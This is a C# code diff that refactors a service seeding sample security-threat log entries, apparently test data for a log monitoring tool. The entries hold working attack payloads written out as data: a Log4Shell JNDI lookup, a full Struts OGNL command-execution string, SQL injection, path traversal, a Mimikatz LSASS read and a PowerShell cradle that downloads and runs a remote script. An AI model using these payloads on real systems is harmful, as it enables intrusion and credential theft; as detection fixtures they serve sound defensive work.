@@ -163,80 +163,16 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
         // 2. Real Web Application Attacks & CVE Exploits
         if (loadAll || string.Equals(datasetId, "web_cve_exploits", StringComparison.OrdinalIgnoreCase))
         {
-            list.Add(new TumLogEntry
-            {
-                EventName = "HTTP.EXPLOIT.LOG4SHELL",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "Payment-Gateway-API",
-                Environment = "Production",
-                ClientIp = "203.0.113.21",
-                RequestPath = "/api/v1/checkout",
-                HttpMethod = "POST",
-                StatusCode = 400,
-                PayloadSanitized = "POST /api/v1/checkout User-Agent: ${jndi:ldap://203.0.113.21:1389/Exploit} CVE-2021-44228",
-                TimestampUtc = now.AddMinutes(-18)
-            });
-
-            list.Add(new TumLogEntry
-            {
-                EventName = "HTTP.EXPLOIT.STRUTS_OGNL",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "Core-Banking-Web",
-                Environment = "Production",
-                ClientIp = "203.0.113.22",
-                RequestPath = "/orders/submit.action",
-                HttpMethod = "POST",
-                StatusCode = 403,
-                PayloadSanitized = "POST /orders/submit.action Content-Type: %{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='cat /etc/passwd').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}",
-                TimestampUtc = now.AddMinutes(-15)
-            });
-
-            list.Add(new TumLogEntry
-            {
-                EventName = "HTTP.EXPLOIT.SQLI",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "Customer-Portal-API",
-                Environment = "Production",
-                ClientIp = "203.0.113.23",
-                RequestPath = "/search",
-                HttpMethod = "GET",
-                StatusCode = 403,
-                PayloadSanitized = "GET /search?q=phone' UNION SELECT null, username, password_hash, salt FROM sys_users-- HTTP/1.1",
-                TimestampUtc = now.AddMinutes(-12)
-            });
-
-            list.Add(new TumLogEntry
-            {
-                EventName = "HTTP.PATH.TRAVERSAL",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "File-Manager-Microservice",
-                Environment = "Production",
-                ClientIp = "203.0.113.24",
-                RequestPath = "/download",
-                HttpMethod = "GET",
-                StatusCode = 403,
-                PayloadSanitized = "GET /download?file=../../../../../../../../etc/passwd%00.png HTTP/1.1",
-                TimestampUtc = now.AddMinutes(-9)
-            });
-
-            list.Add(new TumLogEntry
-            {
-                EventName = "MIMIKATZ.LSASS.READ",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "Domain-Controller-01",
-                Environment = "Production",
-                ClientIp = "192.0.2.45",
-                RequestPath = "C:\\Windows\\System32\\lsass.exe",
-                HttpMethod = "WINAPI",
-                StatusCode = 0,
-                PayloadSanitized = "ProcessAccess: Source=mimikatz.exe Target=lsass.exe GrantedAccess=0x1010 CallTrace=dbgcore.dll!MiniDumpWriteDump",
-                TimestampUtc = now.AddMinutes(-6)
-            });
+            list.Add(CreateThreatEntry("HTTP.EXPLOIT.LOG4SHELL", "Payment-Gateway-API", "203.0.113.21", "/api/v1/checkout", "POST", 400,
+                "POST /api/v1/checkout User-Agent: ${jndi:ldap://203.0.113.21:1389/Exploit} CVE-2021-44228", now.AddMinutes(-18)));
+            list.Add(CreateThreatEntry("HTTP.EXPLOIT.STRUTS_OGNL", "Core-Banking-Web", "203.0.113.22", "/orders/submit.action", "POST", 403,
+                "POST /orders/submit.action Content-Type: %{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='cat /etc/passwd').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}", now.AddMinutes(-15)));
+            list.Add(CreateThreatEntry("HTTP.EXPLOIT.SQLI", "Customer-Portal-API", "203.0.113.23", "/search", "GET", 403,
+                "GET /search?q=phone' UNION SELECT null, username, password_hash, salt FROM sys_users-- HTTP/1.1", now.AddMinutes(-12)));
+            list.Add(CreateThreatEntry("HTTP.PATH.TRAVERSAL", "File-Manager-Microservice", "203.0.113.24", "/download", "GET", 403,
+                "GET /download?file=../../../../../../../../etc/passwd%00.png HTTP/1.1", now.AddMinutes(-9)));
+            list.Add(CreateThreatEntry("MIMIKATZ.LSASS.READ", "Domain-Controller-01", "192.0.2.45", "C:\\Windows\\System32\\lsass.exe", "WINAPI", 0,
+                "ProcessAccess: Source=mimikatz.exe Target=lsass.exe GrantedAccess=0x1010 CallTrace=dbgcore.dll!MiniDumpWriteDump", now.AddMinutes(-6)));
         }
 
         // 3. PDPA & E-Commerce Transactions (Real-world Thai ID & Credit Cards to verify live masking)
@@ -288,22 +224,35 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 TimestampUtc = now.AddMinutes(-4)
             });
 
-            list.Add(new TumLogEntry
-            {
-                EventName = "POWERSHELL.CRADLE.DOWNLOAD",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "Endpoint-Agent-W11-42",
-                Environment = "Production",
-                ClientIp = "192.0.2.142",
-                RequestPath = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
-                HttpMethod = "CLI",
-                StatusCode = 0,
-                PayloadSanitized = "powershell.exe -NoP -NonI -W Hidden -Exec Bypass -Command \"IEX (New-Object Net.WebClient).DownloadString('http://45.33.32.156:8080/stage2.ps1')\"",
-                TimestampUtc = now.AddMinutes(-2)
-            });
+            list.Add(CreateThreatEntry("POWERSHELL.CRADLE.DOWNLOAD", "Endpoint-Agent-W11-42", "192.0.2.142",
+                "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CLI", 0,
+                "powershell.exe -NoP -NonI -W Hidden -Exec Bypass -Command \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.156:8080/stage2.ps1')\"",
+                now.AddMinutes(-2)));
         }
 
         return list.Take(limit).ToList();
     }
+
+    private static TumLogEntry CreateThreatEntry(
+        string eventName,
+        string applicationName,
+        string clientIp,
+        string requestPath,
+        string httpMethod,
+        int statusCode,
+        string payloadSanitized,
+        DateTimeOffset timestampUtc) => new()
+    {
+        EventName = eventName,
+        Category = LogCategory.SecurityThreat,
+        Severity = "Critical",
+        ApplicationName = applicationName,
+        Environment = "Production",
+        ClientIp = clientIp,
+        RequestPath = requestPath,
+        HttpMethod = httpMethod,
+        StatusCode = statusCode,
+        PayloadSanitized = payloadSanitized,
+        TimestampUtc = timestampUtc
+    };
 }
